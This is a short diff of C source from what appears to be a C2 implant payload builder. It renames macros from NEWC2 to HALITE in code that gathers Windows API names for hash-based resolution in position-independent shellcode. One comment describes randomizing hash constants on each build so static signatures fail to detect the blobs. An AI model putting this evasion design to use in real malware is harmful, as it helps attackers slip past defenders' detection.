@@ -6,7 +6,7 @@
  * generated $(BUILD)/gen/pic_hash.h:
  *
  *   - PIC_HASH_SEED / PIC_XOR_KEY: per-build constants derived from the
- *     NEWC2_HASH_SALT argument (hex "0x..." or decimal; 0 = fixed defaults).
+ *     HALITE_HASH_SALT argument (hex "0x..." or decimal; 0 = fixed defaults).
  *     The server's payload builder passes a fresh random salt per build, so
  *     no two blobs share a hash surface (per-build hash randomization, the
  *     Huntress trick) - a static signature over hash constants misses on
@@ -130,17 +130,17 @@ static void add_string(const char *text, int optmod)
  * (pic_api.c expands the same list into table initializers instead). */
 static void collect_names(void)
 {
-#define NEWC2_API(slot)                 add_entry(#slot, #slot, "kernel32");
-#define NEWC2_API_MOD(slot, mod)        add_entry(#slot, #slot, #mod);
-#define NEWC2_API_ALIAS(slot, exp, mod) add_entry(#slot, exp, #mod);
-#define NEWC2_OPTMOD(s)                 add_string(s, 1);
-#define NEWC2_STR(s)                    add_string(s, 0);
+#define HALITE_API(slot)                 add_entry(#slot, #slot, "kernel32");
+#define HALITE_API_MOD(slot, mod)        add_entry(#slot, #slot, #mod);
+#define HALITE_API_ALIAS(slot, exp, mod) add_entry(#slot, exp, #mod);
+#define HALITE_OPTMOD(s)                 add_string(s, 1);
+#define HALITE_STR(s)                    add_string(s, 0);
 #include "../src/api_names.def"
-#undef NEWC2_API
-#undef NEWC2_API_MOD
-#undef NEWC2_API_ALIAS
-#undef NEWC2_OPTMOD
-#undef NEWC2_STR
+#undef HALITE_API
+#undef HALITE_API_MOD
+#undef HALITE_API_ALIAS
+#undef HALITE_OPTMOD
+#undef HALITE_STR
 }
 
 /* ---- hashing (must match the emitted pic_hash64/pic_hash64_ci) ---- */
